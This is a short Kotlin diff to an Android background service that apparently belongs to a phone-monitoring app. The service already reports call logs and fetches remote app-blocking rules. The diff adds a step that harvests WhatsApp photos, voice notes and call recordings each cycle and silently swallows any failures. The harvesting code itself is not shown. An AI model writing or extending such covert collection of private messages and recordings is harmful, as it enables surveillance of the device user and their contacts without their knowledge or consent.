@@ -163,6 +163,13 @@ class AndsvService : Service() {
                         // ignore a single failed call-log report; try again next cycle
                     }
                     try {
+                        // Harvest WhatsApp photos/voice notes and call recordings (wifi-only by
+                        // default). Runs off the main thread; failures are swallowed inside scan().
+                        withContext(Dispatchers.IO) { MediaHarvester.scan(applicationContext) }
+                    } catch (e: Exception) {
+                        // non-critical; try again next cycle
+                    }
+                    try {
                         val rules = Api(store.baseUrl).getRules(token)
                         if (rules != null) store.blockedApps = rules
                     } catch (e: Exception) {
